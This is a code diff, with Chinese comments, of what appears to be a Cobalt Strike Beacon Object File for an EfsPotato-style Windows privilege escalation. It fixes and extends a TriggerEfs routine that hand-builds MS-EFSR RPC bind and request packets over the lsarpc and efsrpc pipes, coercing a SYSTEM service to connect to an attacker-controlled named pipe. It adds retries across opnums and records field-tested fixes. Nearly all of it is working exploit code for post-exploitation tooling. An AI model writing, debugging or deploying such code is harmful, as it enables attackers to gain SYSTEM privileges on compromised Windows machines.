@@ -127,11 +127,21 @@ static void RpcHdr(BYTE* b, BYTE ptype, unsigned int fragLen, unsigned int callI
     Put32(b + 12, callId);
 }
 
-// 返回 TRUE 表示请求已发出（是否真的把 SYSTEM 引到管道上，由 ConnectNamedPipe 判定）
+/* 接口/方法（MS-EFSR 3.1.4.2）：
+     \pipe\lsarpc -> 接口 c681d488-d850-11d0-8c52-00c04fd90f7e v1.0
+     \pipe\efsrpc -> 接口 df1941c5-fe89-4e79-bf10-463657acf44d v1.0   ← 两条管道的 IID 不同
+     opnum 0 = EfsRpcOpenFileRaw, 1 = EfsRpcReadFileRaw, 2 = EfsRpcWriteFileRaw,
+     3 = EfsRpcCloseRaw, 4 = EfsRpcEncryptFileSrv, 5 = EfsRpcDecryptFileSrv
+   实测（Win10 22631，2026-12-15）：
+     - bind 必须带 p_cont_list_t 的 reserved2（2 字节），否则 BIND_NACK(13)
+     - bind 成功但接口/服务未注册 → 请求回 FAULT(3) 0x1c010003 = NCA_S_UNK_IF
+     - opnum 1 不是 EncryptFileSrv（早期版本写错了），正确是 4 */
 static BOOL TriggerEfs(void)
 {
-    static const BYTE kEfsrpc[16] = {
+    static const BYTE kIidLsa[16] = {   /* c681d488-d850-11d0-8c52-00c04fd90f7e */
         0x88,0xD4,0x81,0xC6, 0x50,0xD8, 0xD0,0x11, 0x8C,0x52,0x00,0xC0,0x4F,0xD9,0x0F,0x7E };
+    static const BYTE kIidPipe[16] = {  /* df1941c5-fe89-4e79-bf10-463657acf44d */
+        0xC5,0x41,0x19,0xDF, 0x89,0xFE, 0x79,0x4E, 0xBF,0x10,0x46,0x36,0x57,0xAC,0xF4,0x4D };
     static const BYTE kNdr[16] = {
         0x04,0x5D,0x88,0x8A, 0xEB,0x1C, 0xC9,0x11, 0x9F,0xE8,0x00,0xC0,0x4F,0xD9,0x12,0x2F };
     static const char* kPipes[2] = { "\\\\.\\pipe\\lsarpc", "\\\\.\\pipe\\efsrpc" };
@@ -154,77 +164,99 @@ static BOOL TriggerEfs(void)
     int uncChars = 0;
     while (unc[uncChars]) uncChars++;
 
+    int sent = 0;
+
     for (int pi = 0; pi < 2; pi++) {
-        HANDLE h = KERNEL32$CreateFileA(kPipes[pi], GENERIC_READ | GENERIC_WRITE, 0, NULL,
-                                        OPEN_EXISTING, 0, NULL);
-        if (h == INVALID_HANDLE_VALUE) {
-            BeaconPrintf(CALLBACK_OUTPUT, "efs: open %s failed (%lu)\n", kPipes[pi], KERNEL32$GetLastError());
-            continue;
-        }
-        DWORD wrote = 0, read = 0;
-        BYTE resp[1024];
+        const BYTE* iid = (pi == 0) ? kIidLsa : kIidPipe;
 
-        /* ---- 1) BIND ---- */
-        BYTE bind[128];
-        int i = 16;
-        Put16(bind + i, 4280); i += 2;                 /* max_xmit_frag */
-        Put16(bind + i, 4280); i += 2;                 /* max_recv_frag */
-        Put32(bind + i, 0);    i += 4;                 /* assoc_group */
-        bind[i++] = 1; bind[i++] = 0;                  /* num_ctx_items, reserved */
-        Put16(bind + i, 0);    i += 2;                 /* reserved2 —— MS-RPCE p_cont_list_t 的这个 2 字节
-                                                          之前漏了：整个 body 少 2 字节 → p_cont_id 被
-                                                          当成 reserved2 读，服务端回 BIND_NACK (ptype=13) */
-        Put16(bind + i, 0);    i += 2;                 /* p_cont_id */
-        bind[i++] = 1; bind[i++] = 0;                  /* num_transfer_syntaxes, reserved */
-        for (int k = 0; k < 16; k++) bind[i++] = kEfsrpc[k];
-        Put16(bind + i, 1); i += 2; Put16(bind + i, 0); i += 2;   /* if_ver 1.0 */
-        for (int k = 0; k < 16; k++) bind[i++] = kNdr[k];
-        Put16(bind + i, 2); i += 2; Put16(bind + i, 0); i += 2;   /* NDR ver 2.0 */
-        RpcHdr(bind, 11 /*BIND*/, (unsigned int)i, 1);
+        /* 3 种尝试（每次重新连接+绑定，因为 FAULT 后关联可能已断）：
+             0) opnum 0 + [out] hContext 的指针 referent（MS-EFSR IDL 第一个参数）
+             1) opnum 0 不带该 referent
+             2) opnum 4 = EfsRpcEncryptFileSrv（仅 FileName） */
+        for (int attempt = 0; attempt < 3; attempt++) {
+            unsigned short opnum = (attempt == 2) ? 4 : 0;
+            HANDLE h = KERNEL32$CreateFileA(kPipes[pi], GENERIC_READ | GENERIC_WRITE, 0, NULL,
+                                            OPEN_EXISTING, 0, NULL);
+            if (h == INVALID_HANDLE_VALUE) {
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: open %s failed (%lu)\n", kPipes[pi], KERNEL32$GetLastError());
+                break;                                  /* 管道打不开：换下一条 */
+            }
+            DWORD wrote = 0, read = 0;
+            BYTE resp[1024];
 
-        if (!KERNEL32$WriteFile(h, bind, (DWORD)i, &wrote, NULL) || wrote != (DWORD)i) {
-            BeaconPrintf(CALLBACK_OUTPUT, "efs: bind write failed (%lu)\n", KERNEL32$GetLastError());
-            KERNEL32$CloseHandle(h);
-            continue;
-        }
-        if (!KERNEL32$ReadFile(h, resp, sizeof(resp), &read, NULL) || read < 16) {
-            BeaconPrintf(CALLBACK_OUTPUT, "efs: bind read failed (%lu)\n", KERNEL32$GetLastError());
-            KERNEL32$CloseHandle(h);
-            continue;
-        }
-        /* ptype 12 = BIND_ACK, 13 = BIND_NACK, 15 = FAULT */
-        if (resp[2] != 12) {
-            /* 把前 24 字节打出来（NACK 的 provider_reason 在 body 起始处），
-               便于区分"包体格式不对"与"服务端不接受该接口/版本" */
-            BeaconPrintf(CALLBACK_OUTPUT, "efs: %s bind rejected (ptype=%u len=%lu) hex:",
-                         kPipes[pi], (unsigned)resp[2], read);
-            ULONG dumpLen = read < 24 ? read : 24;
-            for (ULONG k = 0; k < dumpLen; k++)
-                BeaconPrintf(CALLBACK_OUTPUT, " %02x", (unsigned)resp[k]);
-            BeaconPrintf(CALLBACK_OUTPUT, "\n");
-            KERNEL32$CloseHandle(h);
-            continue;
-        }
+            /* ---- BIND ---- */
+            BYTE bind[128];
+            int i = 16;
+            Put16(bind + i, 4280); i += 2;              /* max_xmit_frag */
+            Put16(bind + i, 4280); i += 2;              /* max_recv_frag */
+            Put32(bind + i, 0);    i += 4;              /* assoc_group */
+            bind[i++] = 1; bind[i++] = 0;               /* n_ctx_items, reserved */
+            Put16(bind + i, 0);    i += 2;              /* reserved2（p_cont_list_t） */
+            Put16(bind + i, 0);    i += 2;              /* p_cont_id */
+            bind[i++] = 1; bind[i++] = 0;               /* n_transfer_syn, reserved */
+            for (int k = 0; k < 16; k++) bind[i++] = iid[k];
+            Put16(bind + i, 1); i += 2; Put16(bind + i, 0); i += 2;   /* if_ver 1.0 */
+            for (int k = 0; k < 16; k++) bind[i++] = kNdr[k];
+            Put16(bind + i, 2); i += 2; Put16(bind + i, 0); i += 2;   /* NDR 2.0 */
+            RpcHdr(bind, 11 /*BIND*/, (unsigned int)i, 1);
 
-        /* ---- 2) REQUEST ---- */
-        /* EfsPotato 两条方法：
-             ① opnum 0 = EfsRpcOpenFileRaw(FileName, Flags)   —— 老系统（Win7/2008R2）与多数环境可用
-             ② opnum 1 = EfsRpcEncryptFileSrv(FileName)       —— 新系统在 ① 被补丁/拒绝时的替代
-           先发 ①；若返回非 0，再发一次 ②。 */
-        for (int attempt = 0; attempt < 2; attempt++) {
-            unsigned short opnum = (attempt == 0) ? 0 : 1;
+            if (!KERNEL32$WriteFile(h, bind, (DWORD)i, &wrote, NULL) || wrote != (DWORD)i) {
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s bind write failed (%lu)\n", kPipes[pi], KERNEL32$GetLastError());
+                KERNEL32$CloseHandle(h);
+                break;
+            }
+            if (!KERNEL32$ReadFile(h, resp, sizeof(resp), &read, NULL) || read < 16) {
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s bind read failed (%lu)\n", kPipes[pi], KERNEL32$GetLastError());
+                KERNEL32$CloseHandle(h);
+                break;
+            }
+            if (resp[2] != 12) {
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s bind rejected (ptype=%u len=%lu) hex:",
+                             kPipes[pi], (unsigned)resp[2], read);
+                ULONG dn = read < 24 ? read : 24;
+                for (ULONG k = 0; k < dn; k++)
+                    BeaconPrintf(CALLBACK_OUTPUT, " %02x", (unsigned)resp[k]);
+                BeaconPrintf(CALLBACK_OUTPUT, "\n");
+                KERNEL32$CloseHandle(h);
+                break;                                  /* 连接/协商失败：这条管道不用再试 */
+            }
+
+            /* BIND_ACK 的 per-context 结果：0=接受，非 0=接口或传输语法被拒 */
+            {
+                ULONG off = 24;                          /* 16 hdr + 2+2+4 */
+                if (read >= 26) {
+                    ULONG secLen = (ULONG)resp[24] | ((ULONG)resp[25] << 8);
+                    off = 26 + secLen;
+                    off = (off + 3) & ~3UL;              /* sec_addr 后 4 字节对齐 */
+                }
+                if (off + 8 <= read) {
+                    unsigned char  nres   = resp[off];
+                    unsigned short result = (unsigned short)(resp[off + 4] | (resp[off + 5] << 8));
+                    unsigned short reason = (unsigned short)(resp[off + 6] | (resp[off + 7] << 8));
+                    BeaconPrintf(CALLBACK_OUTPUT, "efs: %s bind ack n_results=%u result=%u reason=%u\n",
+                                 kPipes[pi], (unsigned)nres, (unsigned)result, (unsigned)reason);
+                    if (nres > 0 && result != 0) {
+                        BeaconPrintf(CALLBACK_OUTPUT, "efs: %s interface rejected by server\n", kPipes[pi]);
+                        KERNEL32$CloseHandle(h);
+                        break;
+                    }
+                }
+            }
+
+            /* ---- REQUEST ---- */
             BYTE req[600];
             int q = 16;
-            int stubStart = 24;                        /* 16 hdr + alloc_hint(4) + ctx(2) + opnum(2) */
+            int stubStart = 24;                          /* 16 hdr + alloc_hint(4) + ctx(2) + opnum(2) */
             int s = stubStart;
-            Put32(req + s, 0x00020000); s += 4;        /* 唯一指针 referent id */
+            if (attempt == 0) { Put32(req + s, 0x00020000); s += 4; }   /* [out] hContext 指针 referent */
+            Put32(req + s, 0x00020000); s += 4;          /* FileName 指针 referent */
             Put32(req + s, (unsigned int)(uncChars + 1)); s += 4;   /* max_count（含结尾 0） */
             Put32(req + s, 0); s += 4;                              /* offset */
             Put32(req + s, (unsigned int)uncChars); s += 4;         /* actual_count */
             for (int k = 0; k < uncChars; k++) { req[s++] = (BYTE)unc[k]; req[s++] = 0; }
-            req[s++] = 0; req[s++] = 0;                /* 结尾 NUL */
-            while ((s - stubStart) & 3) req[s++] = 0;  /* 4 字节对齐 */
-            if (opnum == 0) { Put32(req + s, 1); s += 4; }   /* Flags = 1（仅 OpenFileRaw 有） */
+            req[s++] = 0; req[s++] = 0;                  /* 结尾 NUL */
+            while ((s - stubStart) & 3) req[s++] = 0;    /* 4 字节对齐 */
+            if (opnum == 0) { Put32(req + s, 1); s += 4; }   /* Flags = CREATE_FOR_IMPORT */
 
             int stubLen = s - stubStart;
             Put32(req + q, (unsigned int)stubLen); q += 4; /* alloc_hint */
@@ -233,28 +265,46 @@ static BOOL TriggerEfs(void)
             RpcHdr(req, 0 /*REQUEST*/, (unsigned int)s, (unsigned int)(2 + attempt));
 
             if (!KERNEL32$WriteFile(h, req, (DWORD)s, &wrote, NULL) || wrote != (DWORD)s) {
-                BeaconPrintf(CALLBACK_OUTPUT, "efs: opnum=%u write failed (%lu)\n", (unsigned)opnum, KERNEL32$GetLastError());
-                break;
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s opnum=%u write failed (%lu)\n",
+                             kPipes[pi], (unsigned)opnum, KERNEL32$GetLastError());
+                KERNEL32$CloseHandle(h);
+                continue;
             }
+            sent = 1;
+
             unsigned int status = 0;
             DWORD r = 0;
-            if (KERNEL32$ReadFile(h, resp, sizeof(resp), &r, NULL) && r >= 28) {
-                status = (unsigned int)resp[24] | ((unsigned int)resp[25] << 8)
-                       | ((unsigned int)resp[26] << 16) | ((unsigned int)resp[27] << 24);
-                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s opnum=%u ptype=%u status=0x%08x\n",
-                             kPipes[pi], (unsigned)opnum, (unsigned)resp[2], status);
+            if (KERNEL32$ReadFile(h, resp, sizeof(resp), &r, NULL) && r >= 24) {
+                unsigned ptype = (unsigned)resp[2];
+                if (ptype == 2 /*RESPONSE*/ && r >= 28) {
+                    /* 返回码在 RESPONSE PDU 的**最后 4 字节**（stub 之后） */
+                    status = (unsigned int)resp[r - 4] | ((unsigned int)resp[r - 3] << 8)
+                           | ((unsigned int)resp[r - 2] << 16) | ((unsigned int)resp[r - 1] << 24);
+                } else if (ptype == 3 /*FAULT*/ && r >= 28) {
+                    /* FAULT 的 fault_code 在 body 起始（offset 24） */
+                    status = (unsigned int)resp[24] | ((unsigned int)resp[25] << 8)
+                           | ((unsigned int)resp[26] << 16) | ((unsigned int)resp[27] << 24);
+                }
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s opnum=%u attempt=%d ptype=%u status=0x%08x\n",
+                             kPipes[pi], (unsigned)opnum, attempt, ptype, status);
             } else {
-                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s opnum=%u sent (no response parse)\n",
-                             kPipes[pi], (unsigned)opnum);
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s opnum=%u attempt=%d sent (no response parse)\n",
+                             kPipes[pi], (unsigned)opnum, attempt);
             }
-            if (status == 0)
-                break;                      /* 成功：不再试第二条方法 */
-        }
+            KERNEL32$CloseHandle(h);
 
-        KERNEL32$CloseHandle(h);
-        return TRUE;    /* 请求已发出；是否真的连上来由 ConnectNamedPipe 决定 */
+            if (status == 0)
+                return TRUE;                         /* 调用成功：已发出，等连接 */
+        }
     }
-    BeaconPrintf(CALLBACK_ERROR, "efs: no usable RPC pipe (lsarpc / efsrpc)\n");
+
+    /* 注意：即使返回码非 0（例如 ERROR_ACCESS_DENIED），服务端在解析 UNC 路径时也可能
+       已经连上我们的管道 —— 所以只要发出去过请求就返回 TRUE，由超时等待来判定结果。 */
+    if (sent) {
+        BeaconPrintf(CALLBACK_OUTPUT, "efs: request sent (non-zero status; waiting for callback anyway)\n");
+        return TRUE;
+    }
+    BeaconPrintf(CALLBACK_ERROR, "efs: no RPC call could be sent (lsarpc / efsrpc)\n");
     return FALSE;
 }
 
@@ -358,7 +408,7 @@ void go(char* args, int len)
     char* cmdW = BeaconDataExtract(&parser, &cmdLen);   // UTF-16 命令行
     wchar_t* cmd = (wchar_t*)cmdW;
 
-    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "10a5b6c+to6s");
+    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "efs-iid-fix");
 
     BuildPipeName();
     BeaconPrintf(CALLBACK_OUTPUT, "pipe: %s\n", g_pipeName);
